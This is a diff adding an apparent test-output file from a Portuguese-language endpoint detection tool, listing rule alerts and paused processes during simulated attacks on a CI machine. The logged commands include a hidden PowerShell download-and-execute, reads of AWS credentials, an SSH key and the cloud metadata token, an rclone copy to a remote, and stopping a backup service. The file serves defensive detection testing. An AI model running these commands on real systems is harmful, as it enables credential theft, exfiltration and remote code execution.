@@ -1,0 +1,58 @@
+R32 rede
+R32 linha
+R33
+19
+conteudo de teste
+R34
+R35
+R36
+normal
+R37
+R39
+estranho vivo; threads suspensas: 5/5
+metadados vivo; threads suspensas: 19/19
+w3wp vivo; threads suspensas: 0/5
+escondido vivo; threads suspensas: 20/20
+rclone vivo; threads suspensas: 0/5
+cmd 2232 vivo; threads suspensas: 2/2
+total 40
+2026-12-24T17:00:50.4611048+00:00 | R27 | Mineração | Alerta | Avisou |  | Possível mineração de criptomoeda: estranho.exe (PID 4064) em C:\Users\Public\md\estranho.exe - conexão a porta usada por pools de mineração (203.0.113.200:7777); confira o programa. Só alerta.
+2026-12-24T17:00:50.0408799+00:00 | R35 | Regra | Alerta | Só observou |  | A porta 445 (compartilhamento de arquivos (SMB)) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:50.0300297+00:00 | R35 | Regra | Alerta | Só observou |  | A porta 3389 (Área de Trabalho Remota) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:35.7688767+00:00 | R39 | Regra | Alerta | Só observou |  | O programa estranho.exe enviou 0,0 GB para a internet em até 1 hora. Enviou para 203.0.113.200. Programa: C:\Users\Public\md\estranho.exe (PID 4064). Se for backup ou cópia combinada, é normal. Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:35.0000000 | R0 | Verificação | Alerta | Avisou |  | Nova porta aberta: TCP 8800 em :: (System)
+2026-12-24T17:00:35.0000000 | R0 | Verificação | Alerta | Avisou |  | Nova porta aberta: TCP 8443 em :: (System)
+2026-12-24T17:00:35.0000000 | R0 | Verificação | Alerta | Avisou |  | Nova porta aberta: TCP 7777 em 203.0.113.200 (peca)
+2026-12-24T17:00:23.8451979+00:00 | R39 | Regra | Alerta | Só observou |  | Programa de envio de arquivos para fora: rclone.exe (usuário runnervm8z2it\runneradmin). Comando: "C:\md\rclone.exe" dorme 15 copy C:\md remoto:pasta --transfers 4  Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:23.7581942+00:00 | R37 | Regra | Critico | Pausou o programa |  | O powershell.exe baixou e executou um programa da internet, escondido (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -w hidden -Command "Start-Sleep 12; iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/a.ps1')"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24T17:00:23.6539695+00:00 | R36 | Regra | Critico | Pausou o programa |  | O servidor w3wp abriu o cmd.exe (usuário runnervm8z2it\runneradmin). Comando: "cmd.exe" /c whoami & ping -n 15 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24T17:00:23.5448330+00:00 | R36 | Regra | Alerta | Avisou |  | O servidor w3wp abriu o cmd.exe (usuário runnervm8z2it\runneradmin). Comando: "cmd.exe" /c echo normal
+2026-12-24T17:00:23.4526619+00:00 | R34 | Regra | Alerta | Só observou |  | Comando para parar um agente de cloud ou de backup (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\sc.exe" stop CobianTeste Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:21.7118770+00:00 | R32 | Regra | Critico | Pausou o programa |  | O programa estranho.exe falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Users\Public\md\estranho.exe" liga 169.254.169.254 80 25  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24T17:00:21.6328159+00:00 | R33 | Regra | Alerta | Só observou |  | O programa peca.exe abriu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm8z2it\runneradmin). Arquivo: C:\Users\runneradmin\.ssh\id_rsa. Programa: C:\md\peca.exe Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:21.6036487+00:00 | R33 | Regra | Alerta | Só observou |  | O cmd.exe leu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\system32\cmd.exe" /c "type %USERPROFILE%\.aws\credentials" Regra em Observar: nada foi bloqueado.
+2026-12-24T17:00:21.5285318+00:00 | R32 | Regra | Critico | Pausou o programa |  | Leitura das credenciais da máquina no serviço de metadados da cloud pelo powershell.exe (usuário runnervm8z2it\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "Start-Sleep 12; Invoke-RestMethod http://169.254.169.254/metadata/identity/oauth2/token *** @{Metadata='true'}"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24T17:00:21.4023167+00:00 | R32 | Regra | Info | Só registrou |  | Leitura dos dados da máquina no serviço de metadados da cloud pelo estranho.exe (usuário runnervm8z2it\runneradmin). Comando: "C:\Users\Public\md\estranho.exe" liga 169.254.169.254 80 25 
+2026-12-24T16:59:54.6951278+00:00 | R32 | Regra | Alerta | Avisou |  | O programa powershell.EXE falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE" -command ". 'D:\a\_temp\8f4f17e3-12d5-4829-a02b-2d0044070983.ps1'"
+2026-12-24T16:59:52.5858118+00:00 | R39 | Teste | Info | Só registrou |  | Teste da regra 39 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5793798+00:00 | R33 | Teste | Info | Só registrou |  | Teste da regra 33 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5718547+00:00 | R32 | Teste | Info | Só registrou |  | Teste da regra 32 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5638004+00:00 | R19 | Teste | Info | Só registrou |  | Teste da regra 19 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5574663+00:00 | R18 | Teste | Info | Só registrou |  | Teste da regra 18 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5519800+00:00 | R12 | Teste | Info | Só registrou |  | Teste da regra 12 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:59:52.5425680+00:00 | R11 | Teste | Info | Só registrou |  | Teste da regra 11 pelo painel: detectado. Nenhuma ação foi feita.
+2026-12-24T16:55:55.7865006+00:00 | R27 | Mineração | Alerta | Avisou |  | Possível mineração de criptomoeda: provjobd.exe3326097004 (PID 8988) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe3326097004 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+2026-12-24T16:55:48.7541149+00:00 | R0 | Ação | Info | Fez |  | Correção: AuditoriaArquivos. Permite ver qual programa abriu as chaves guardadas nas pastas .oci, .aws, .azure e .ssh. Só essas pastas são vigiadas.
+2026-12-24T16:55:35.0000000 | R0 | Ação | Info | Fez |  | Proteção instalada: Proteção automática instalada para 'Teste' (teste), a cada 5 min (sem listas de ameaças). Rede liberada: 10.99.0.0/24.
+2026-12-24T16:55:33.6835466+00:00 | R32 | Regra | Info | Só registrou |  | O programa hosted-compute-agent falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Programa: C:\ProgramData\GitHub\HostedComputeAgent\hosted-compute-agent (PID 7036).
+2026-12-24T16:52:58.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter Virtual Bus': \SystemRoot\System32\drivers\mana_bus.sys
+2026-12-24T16:52:59.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'Microsoft Azure Network Adapter': \SystemRoot\System32\drivers\mana.sys
+2026-12-24T16:54:23.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'WPD File System driver': \SystemRoot\system32\DRIVERS\WUDFRd.sys
+2026-12-24T16:54:38.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'KslD': system32\drivers\wd\KslD.sys
+2026-12-24T16:55:13.0000000 | R0 | Verificação | Alerta | Avisou |  | Novo serviço instalado: Serviço 'Cobian Backup de teste': C:\md\svc.exe
+2026-12-24T16:55:12.0000000 | R0 | Verificação | Info | Só registrou |  | Adicionado a grupo: 'runnervm8z2it\testemd' adicionado ao grupo 'Users' por 'runneradmin'.
+2026-12-24T16:55:11.0000000 | R28 | Regra | Alerta | Avisou |  | Conta criada: Conta 'testemd' criada por 'runneradmin'.
+2026-12-24T16:55:30.8633974+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao sentinela. Sentinela: monitor contínuo de força bruta e criptografia em massa
+2026-12-24T16:55:29.3277505+00:00 | R0 | Ação | Info | Fez |  | Arquivos-isca: 4 arquivos-isca. Detecção de ransomware por arquivos-isca
+2026-12-24T16:55:29.0614713+00:00 | R0 | Ação | Info | Fez |  | Correção: LinhaComandoNoEvento. Sem isso não dá para diferenciar "vssadmin list" de "vssadmin delete shadows".
+2026-12-24T16:55:28.8998423+00:00 | R0 | Ação | Info | Fez |  | Tarefa agendada: \MaisDetect\Protecao forca bruta. Modo automático de força bruta a cada 5 min
